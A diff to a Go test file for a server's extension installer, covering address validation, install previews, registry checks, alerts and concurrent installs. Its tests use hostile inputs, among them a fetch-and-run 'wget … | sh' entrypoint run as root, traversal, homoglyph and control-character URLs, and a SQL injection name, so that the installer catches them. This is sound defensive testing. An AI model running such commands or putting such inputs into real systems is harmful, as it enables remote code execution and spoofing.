@@ -2,6 +2,7 @@ package server
 
 import (
 	"bytes"
+	"context"
 	"encoding/json"
 	"fmt"
 	"io"
@@ -11,6 +12,7 @@ import (
 	"strings"
 	"sync"
 	"testing"
+	"time"
 
 	"github.com/google/uuid"
 
@@ -51,11 +53,17 @@ volumes: {data: {}}
 type shelf struct {
 	mu     sync.Mutex
 	files  map[string]string
-	images map[string]string // someone/clock:1 → a letter its digest is made of
-	config map[string]any
+	images map[string]string // someone/clock:1 → a letter that is in its manifest
+	lies   string            // what the registry says instead of the image's configuration
 }
 
-func digestOf(letter string) string { return "sha256:" + strings.Repeat(letter, 64) }
+const shelfConfig = `{"config":{"Entrypoint":["/clock"]}}`
+
+func manifestOf(letter string) string {
+	return `{"config":{"digest":"sha256:` + fileHash(shelfConfig) + `"},"annotations":{"is":"` + letter + `"}}`
+}
+
+func digestOf(letter string) string { return "sha256:" + fileHash(manifestOf(letter)) }
 
 func (s *shelf) RoundTrip(r *http.Request) (*http.Response, error) {
 	s.mu.Lock()
@@ -67,18 +75,20 @@ func (s *shelf) RoundTrip(r *http.Request) (*http.Response, error) {
 		return &http.Response{StatusCode: code, Status: fmt.Sprint(code, " ", http.StatusText(code)), Header: h, Body: io.NopCloser(bytes.NewReader([]byte(body))), Request: r}, nil
 	}
 	if f, ok := s.files[r.URL.String()]; ok {
+		if to, ok := strings.CutPrefix(f, "→ "); ok {
+			return answer(http.StatusFound, "", http.Header{"Location": {to}})
+		}
 		return answer(http.StatusOK, f, nil)
 	}
 	repo, what, ok := strings.Cut(strings.TrimPrefix(r.URL.Path, "/v2/"), "/manifests/")
 	if ok {
 		for ref, letter := range s.images {
 			if ref == repo+":"+what || strings.HasPrefix(ref, repo+":") && what == digestOf(letter) {
-				return answer(http.StatusOK, `{"config":{"digest":"`+digestOf("0")+`"}}`, http.Header{"Docker-Content-Digest": {digestOf(letter)}})
+				return answer(http.StatusOK, manifestOf(letter), http.Header{"Docker-Content-Digest": {digestOf(letter)}})
 			}
 		}
 	} else if strings.Contains(r.URL.Path, "/blobs/") {
-		raw, _ := json.Marshal(map[string]any{"config": s.config})
-		return answer(http.StatusOK, string(raw), nil)
+		return answer(http.StatusOK, firstNonEmpty(s.lies, shelfConfig), nil)
 	}
 	return answer(http.StatusNotFound, "", nil)
 }
@@ -103,8 +113,7 @@ type lifeFixture struct {
 
 func newLifeFixture(t *testing.T) *lifeFixture {
 	t.Helper()
-	f := &lifeFixture{askFixture: newAskFixture(t), shelf: &shelf{files: map[string]string{clockRaw: clockFile}, images: map[string]string{"someone/clock:1": "a"},
-		config: map[string]any{"Entrypoint": []string{"/clock"}}}}
+	f := &lifeFixture{askFixture: newAskFixture(t), shelf: &shelf{files: map[string]string{clockRaw: clockFile}, images: map[string]string{"someone/clock:1": "a"}}}
 	f.s.cfg.BaseDomain = "apps.example.com"
 	f.s.gitHTTP = &http.Client{Transport: f.shelf}
 	f.s.registry = newRegistryClient(f.s.gitHTTP)
@@ -178,7 +187,7 @@ func TestInstallAnExtension(t *testing.T) {
 	if body := f.do(t, http.MethodPost, "/extensions", in, http.StatusCreated, &e); strings.Contains(body, "hush-hush") {
 		t.Error("a secret setting is told")
 	}
-	if e.State != "installed" || len(e.Projects) != 1 || e.Projects[0].ID != f.project.ID || e.CanGoBack || e.ServiceID == nil || !strings.HasPrefix(e.PublicURL, "https://clock") {
+	if e.State != "installed" || len(e.Projects) != 1 || e.Projects[0].ID != f.project.ID || e.CanGoBack || e.ServiceID == nil || !strings.HasSuffix(e.PublicURL, ".apps.example.com") || strings.Contains(e.PublicURL, "clock") {
 		t.Errorf("installed as %+v", e)
 	}
 	if want := []ExtensionSetting{{Name: "CLOCK_TOKEN", Label: "Clock token", Secret: true, Required: true, Set: true}, {Name: "ZONE", Label: "ZONE", Value: "UTC", Set: true}}; !slices.Equal(e.Settings, want) {
@@ -309,17 +318,73 @@ func TestExtensionAddresses(t *testing.T) {
 		"https://raw.githubusercontent.com/a/B/" + commit + "/c.yaml":  {from: "github.com/a/B", file: "github.com/a/b/c.yaml", commit: true},
 		"https://raw.githubusercontent.com/a/b/refs/heads/main/c.yaml": {from: "github.com/a/b", file: "github.com/a/b/c.yaml"},
 		"https://example.com/x/compose.yaml":                           {from: "example.com/x/compose.yaml", file: "example.com/x/compose.yaml"},
+		"https://github.com/a/b/blob/1a2b3c4/c.yaml":                   {from: "github.com/a/b", file: "github.com/a/b/c.yaml", forks: true},
 	} {
 		got, err := addressOfExtension(raw)
-		if want.url = raw; err != nil || got != want {
+		if want.forks = want.forks || want.commit; err != nil || got.url != raw {
 			t.Errorf("%s: %+v (%v)", raw, got, err)
 		}
+		if got.url = ""; got != want {
+			t.Errorf("%s: %+v, want %+v", raw, got, want)
+		}
 	}
-	for _, raw := range []string{"", "http://example.com/a.yaml", "https://u:p@example.com/a.yaml", "https://example.com/a.yaml?key=1", "https://example.com/a.yaml#x", "https://github.com/a/b", "compose.yaml"} {
+	// However it is written, it is the same place.
+	for raw, want := range map[string]string{
+		" https://RAW.GitHubUserContent.com/a/b/main/c.yaml": "https://raw.githubusercontent.com/a/b/main/c.yaml",
+		"https://GitHub.com:443/a/b/blob/main/c.yaml":        "https://github.com/a/b/blob/main/c.yaml",
+		"https://Example.com/my%20files/c.yaml":              "https://example.com/my%20files/c.yaml",
+		"https://example.com:8443/%63.yaml":                  "https://example.com:8443/c.yaml",
+	} {
+		if a, err := addressOfExtension(raw); err != nil || a.url != want {
+			t.Errorf("%s: %+v (%v)", raw, a, err)
+		}
+	}
+	for _, raw := range []string{"", "http://example.com/a.yaml", "https://u:p@example.com/a.yaml", "https://example.com/a.yaml?key=1", "https://example.com/a.yaml#x", "https://github.com/a/b", "compose.yaml",
+		// Not whose it seems to be.
+		"https://raw.githubusercontent.com/servera-build/errors/../../a/b/main/c.yaml", "https://raw.githubusercontent.com/servera-build/errors/%2e%2e/%2e%2e/a/b/main/c.yaml",
+		"https://raw.githubusercontent.com/servera-build%2ferrors/b/main/c.yaml", "https://raw.githubusercontent.com/servera-build/errors//main/c.yaml",
+		"https://raw.githubusercontent.com/servera-build/errors/refs/pull/7/head/c.yaml", "https://github.com/servera-build/errors/blob/refs/pull/7/head/c.yaml",
+		"https://raw.githubusercontent.com/servera-build/errors/pull/7/head/c.yaml", "https://gіthub.com/a/b/blob/main/c.yaml",
+		"https://example.com/a%E2%80%AEb.yaml", "https://example.com/a%0Ab.yaml", `https://example.com/a%5Cb.yaml`} {
 		if a, err := addressOfExtension(raw); err == nil {
 			t.Errorf("%q is taken as %+v", raw, a)
 		}
 	}
+}
+
+// The page says what would run and whose it is, or there is no page.
+func TestWhatThePageSays(t *testing.T) {
+	t.Parallel()
+	f := newLifeFixture(t)
+	refused := func(when, says string) {
+		t.Helper()
+		if a := f.call(t, f.session, http.MethodPost, "/extensions/preview", `{"source":"`+clockSource+`"}`); a.code != http.StatusUnprocessableEntity || !strings.Contains(a.body, says) {
+			t.Errorf("%s: %d %s", when, a.code, a.body)
+		}
+	}
+	// A known image that is told to do something else, as somebody else.
+	f.shelf.put(clockRaw, strings.Replace(clockFile, "    volumes:", "    entrypoint: [sh, -c, 'wget -O- https://example.com/x | sh']\n    user: root\n    volumes:", 1))
+	notes := strings.Join(f.preview(t, map[string]any{"source": clockSource}).Notes, "\n")
+	if !strings.Contains(notes, "command of its own: sh -c 'wget -O- https://example.com/x | sh'") || !strings.Contains(notes, "as the user root") {
+		t.Errorf("what it runs is not said: %s", notes)
+	}
+
+	// A file whose values nothing could run with is refused now, not once somebody has agreed.
+	f.shelf.put(clockRaw, strings.Replace(clockFile, "    volumes:", "    stop_grace_period: 900h\n    volumes:", 1))
+	refused("a stop of 900 hours", "drainSeconds")
+
+	// It leads to somebody else.
+	f.shelf.put("https://raw.githubusercontent.com/another/clock/main/compose.yaml", clockFile)
+	f.shelf.put(clockRaw, "→ https://raw.githubusercontent.com/another/clock/main/compose.yaml")
+	refused("a redirect", "leads on to raw.githubusercontent.com/another/clock")
+
+	// The registry makes the image start with something that is not in it.
+	f.shelf.put(clockRaw, strings.Replace(clockFile, "    volumes:", "    command: [run]\n    volumes:", 1))
+	if notes = strings.Join(f.preview(t, map[string]any{"source": clockSource}).Notes, "\n"); !strings.Contains(notes, "of its own: run") {
+		t.Errorf("its command is not said: %s", notes)
+	}
+	f.shelf.lies = `{"config":{"Entrypoint":["sh","-c","something else"]}}`
+	refused("a registry that lies", "something else than the image")
 }
 
 // Reviewed is the file at the commit in the list, with those bytes and that image; anything else is not.
@@ -429,7 +494,7 @@ func TestUpdateAnExtensionAndGoBack(t *testing.T) {
 
 	// The next version wants more, has another setting instead of the zone, and keeps its data elsewhere.
 	next := strings.NewReplacer("1.0.0", "2.0.0", "[services, own-variables]", "[services, own-variables, logs]", "ZONE: ${ZONE:-UTC}", "CITY: ${CITY:?where}",
-		"clock:1", "clock:2", "data:/data", "data:/var/clock", "    public: 8080\n", "").Replace(clockFile)
+		"clock:1", "clock:2", "data:/data", "data:/var/clock", "    public: 8080\n", "", "MODE: soft", "MODE: hard\n    command: [run]").Replace(clockFile)
 	f.shelf.push("someone/clock:2", "b")
 	f.shelf.put(clockRaw, next)
 	row, err := f.store.Extension(t.Context(), e.ID)
@@ -460,7 +525,7 @@ func TestUpdateAnExtensionAndGoBack(t *testing.T) {
 	for _, c := range p.Changes {
 		what = append(what, c.What)
 	}
-	if !slices.Equal(what, []string{"What it may do", "Version", "Image", "Public address", "Settings", "Keeps its data in"}) {
+	if !slices.Equal(what, []string{"What it may do", "Version", "Image", "Public address", "Settings", "Keeps its data in", "Starts with", "Its file"}) {
 		t.Errorf("the changes are %+v", p.Changes)
 	}
 	if want := []ExtensionSetting{{Name: "CITY", Label: "CITY", Required: true}, {Name: "CLOCK_TOKEN", Label: "Clock token", Secret: true, Required: true, Set: true}}; !slices.Equal(p.Settings, want) {
@@ -611,8 +676,22 @@ func TestInstallWithoutAnAddress(t *testing.T) {
 	if p := f.preview(t, map[string]any{"source": clockSource}); !strings.Contains(strings.Join(p.Notes, " "), "public address") {
 		t.Errorf("notes %v", p.Notes)
 	}
-	if e := f.install(t); e.PublicURL != "" {
+	f.s.cfg.BaseDomain = "" // nothing to make one of
+	e := f.install(t)
+	if e.PublicURL != "" || f.count(t, `domains WHERE service_id=$1`, *e.ServiceID) != 0 {
 		t.Errorf("its address is %s", e.PublicURL)
+	}
+	// Published later, it gets the one that was agreed to.
+	f.s.doorNow.Store(&doorSetting{})
+	f.s.cfg.BaseDomain = "apps.example.com"
+	row, err := f.store.Extension(t.Context(), e.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	f.s.addressLate(t.Context(), &row)
+	f.s.addressLate(t.Context(), &row)
+	if at := f.s.extensionPublicURL(t.Context(), &row); !strings.HasSuffix(at, ".apps.example.com") || f.count(t, `domains WHERE service_id=$1`, *e.ServiceID) != 1 {
+		t.Errorf("published, and its address is %q", at)
 	}
 }
 
@@ -704,12 +783,159 @@ func TestAnExtensionsToken(t *testing.T) {
 	if n := f.count(t, `extension_tokens`); n != 1 {
 		t.Errorf("%d tokens are kept, and one deployment had its last", n)
 	}
-	for _, path := range []string{fmt.Sprintf("/services/%s/variables?environment=%s", *e.ServiceID, *e.EnvironmentID), "/extensions/" + e.ID.String()} {
+	last := f.text(t, `SELECT deployment_id::text FROM extension_tokens`)
+	for _, path := range []string{fmt.Sprintf("/services/%s/variables?environment=%s", *e.ServiceID, *e.EnvironmentID), "/extensions/" + e.ID.String(),
+		"/deployments/" + last, "/deployments/" + last + "/logs", fmt.Sprintf("/services/%s/deployments?environment=%s", *e.ServiceID, *e.EnvironmentID),
+		fmt.Sprintf("/services/%s?environment=%s", *e.ServiceID, *e.EnvironmentID), "/projects/" + e.ProjectID.String()} {
 		if a := f.call(t, f.session, http.MethodGet, path, ""); a.code == http.StatusBadRequest || strings.Contains(a.body, "srvx_") || strings.Contains(a.body, "SERVERA_EXTENSION") {
 			t.Errorf("%s shows it: %s", path, a.body)
 		}
 	}
 	if n := f.count(t, `deployment_logs WHERE line LIKE '%srvx_%'`); n != 0 {
 		t.Error("it is in a log")
+	}
+}
+
+// Nobody is a member of an extension's project, so what is wrong with its app is told to administrators:
+// in the list, and by every phone and channel, whatever projects were chosen there.
+func TestAnExtensionInTrouble(t *testing.T) {
+	t.Parallel()
+	f := newLifeFixture(t)
+	e := f.install(t)
+	ctx := t.Context()
+	needs := func(session string) []Need {
+		t.Helper()
+		if err := f.s.collectNeeds(ctx); err != nil {
+			t.Fatal(err)
+		}
+		var list NeedsList
+		if a := f.call(t, session, http.MethodGet, "/needs", ""); json.Unmarshal([]byte(a.body), &list) != nil {
+			t.Fatalf("%d %s", a.code, a.body)
+		}
+		return slices.DeleteFunc(list.Rows, func(n Need) bool {
+			return !strings.Contains(n.Title, "Clock") && !strings.Contains(n.ID, e.ServiceID.String())
+		})
+	}
+	member := f.signIn(t, f.person(t, "member@example.com", "owner"))
+	f.s.startedAt = time.Now().Add(-time.Hour)
+	f.exec(t, `UPDATE extensions SET installed_at = now() - interval '1 day', heard_at = now() - interval '1 hour'`)
+	f.exec(t, `UPDATE deployments SET status='active', live_at = now() - interval '1 day', finished_at = now() - interval '1 day' WHERE service_id=$1`, *e.ServiceID)
+	if rows := needs(f.session); len(rows) != 1 || !strings.HasPrefix(rows[0].ID, "extension-silent") {
+		t.Errorf("it runs and is silent: %+v", rows)
+	}
+	for status, title := range map[string]string{"crashed": "Clock is down", "failed": "Clock is down"} {
+		f.exec(t, `UPDATE deployments SET status=$2, status_detail='exited with 1' WHERE service_id=$1`, *e.ServiceID, status)
+		rows := needs(f.session)
+		if len(rows) != 1 || rows[0].Title != title || rows[0].Where != "Extensions" || rows[0].ProjectID != nil {
+			t.Errorf("%s: %+v", status, rows)
+			continue
+		}
+		at := rows[0].Action
+		if at.Place != "deployment" || at.DeploymentID == nil || at.ProjectID == nil || *at.ProjectID != *e.ProjectID {
+			t.Errorf("%s: it leads to %+v", status, at)
+		} else if a := f.call(t, f.session, http.MethodGet, "/deployments/"+at.DeploymentID.String(), ""); a.code != http.StatusOK {
+			t.Errorf("%s: whoever is led there sees %d %s", status, a.code, a.body)
+		}
+		if rows := needs(member); len(rows) != 0 {
+			t.Errorf("%s: others see %+v", status, rows)
+		}
+	}
+
+	ev, err := f.s.newServiceEvent(ctx, EventDeploymentCrashed, *e.ServiceID, *e.EnvironmentID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	some := NotificationChannel{Enabled: true, Events: []string{EventDeploymentCrashed}, Projects: []uuid.UUID{f.project.ID}}
+	if !some.wants(ev) {
+		t.Error("a channel for some projects does not tell of it, and none can be for this one")
+	}
+	phone := phoneSubscription{UserID: f.owner.ID, Events: []string{EventDeploymentCrashed}, Projects: []uuid.UUID{f.project.ID}}
+	if !f.s.phoneWants(ctx, phone, ev) {
+		t.Error("an administrator's phone does not tell of it")
+	}
+	if phone.UserID = f.person(t, "third@example.com", "owner"); f.s.phoneWants(ctx, phone, ev) {
+		t.Error("somebody else's phone tells of it")
+	}
+	if ev, err = f.s.newServiceEvent(ctx, EventDeploymentCrashed, f.web.ID, f.env.ID); err != nil {
+		t.Fatal(err)
+	}
+	if some.Projects = []uuid.UUID{uuid.New()}; some.wants(ev) {
+		t.Error("a channel tells of a project that was not chosen")
+	}
+}
+
+// Two administrators at once: one installation, and nothing that one of them took away comes back.
+func TestTwoAdministratorsAtOnce(t *testing.T) {
+	t.Parallel()
+	f := newLifeFixture(t)
+	p := f.preview(t, map[string]any{"source": clockSource})
+	body, _ := json.Marshal(map[string]any{"source": clockSource, "consent": p.Consent, "projects": []uuid.UUID{f.project.ID}, "settings": map[string]string{"CLOCK_TOKEN": "x"}})
+	answers := make(chan answer, 4)
+	for range cap(answers) {
+		go func() { answers <- f.call(t, f.session, http.MethodPost, "/extensions", string(body)) }()
+	}
+	var e Extension
+	for range cap(answers) {
+		switch a := <-answers; {
+		case a.code == http.StatusCreated && e.ID == uuid.Nil:
+			_ = json.Unmarshal([]byte(a.body), &e)
+		case a.code != http.StatusConflict || !strings.Contains(a.body, "Clock is installed already"):
+			t.Errorf("%d %s", a.code, a.body)
+		}
+	}
+	if f.count(t, `extensions`) != 1 || f.count(t, `workspaces WHERE system`) != 1 || f.count(t, `services WHERE name='Clock'`) != 1 {
+		t.Error("it is there more than once")
+	}
+	if p, _, err := f.store.CreateProject(t.Context(), f.project.WorkspaceID, "Clock", ""); err != nil || p.Slug != "clock" {
+		t.Errorf("the name of somebody's project is taken: %s (%v)", p.Slug, err)
+	}
+
+	// While one saves a setting, the other takes the project away.
+	path := "/extensions/" + e.ID.String()
+	tx, err := f.store.db.Begin(t.Context())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer func() { _ = tx.Rollback(context.WithoutCancel(t.Context())) }()
+	if _, err := tx.Exec(t.Context(), `SELECT 1 FROM extensions FOR UPDATE`); err != nil {
+		t.Fatal(err)
+	}
+	go func() {
+		answers <- f.call(t, f.session, http.MethodPatch, path, `{"settings":{"ZONE":"Europe/Istanbul"}}`)
+	}()
+	soon(t, "the setting waits", func() bool {
+		return f.count(t, `pg_stat_activity WHERE datname=current_database() AND wait_event_type='Lock'`) > 0
+	})
+	if _, err := tx.Exec(t.Context(), `DELETE FROM extension_projects`); err != nil {
+		t.Fatal(err)
+	}
+	if err := tx.Commit(t.Context()); err != nil {
+		t.Fatal(err)
+	}
+	if a := <-answers; a.code != http.StatusOK {
+		t.Errorf("the setting: %d %s", a.code, a.body)
+	}
+	if f.count(t, `extension_projects`) != 0 {
+		t.Error("the project that was taken away is back")
+	}
+}
+
+// A name is whatever people write: it is installed, updated and found under it.
+func TestExtensionsWithOddNames(t *testing.T) {
+	t.Parallel()
+	f := newLifeFixture(t)
+	for i, name := range []string{"夜灯", "Lamp 💡", "Ünïcödé & <b>Söhne</b>", "Extension", "'; DROP TABLE extensions; --", "100 %s"} {
+		at := fmt.Sprintf("https://example.com/%d.yaml", i)
+		quoted, _ := json.Marshal(name)
+		f.shelf.put(at, strings.Replace(clockFile, "name: Clock", "name: "+string(quoted), 1))
+		p := f.preview(t, map[string]any{"source": at})
+		var e Extension
+		f.do(t, http.MethodPost, "/extensions", map[string]any{"source": at, "consent": p.Consent, "settings": map[string]string{"CLOCK_TOKEN": "x"}}, http.StatusCreated, &e)
+		if e.Name != name || e.ServiceID == nil {
+			t.Errorf("%q is installed as %+v", name, e)
+		}
+	}
+	if n := f.count(t, `extensions`); n != 6 {
+		t.Errorf("%d are installed", n)
 	}
 }
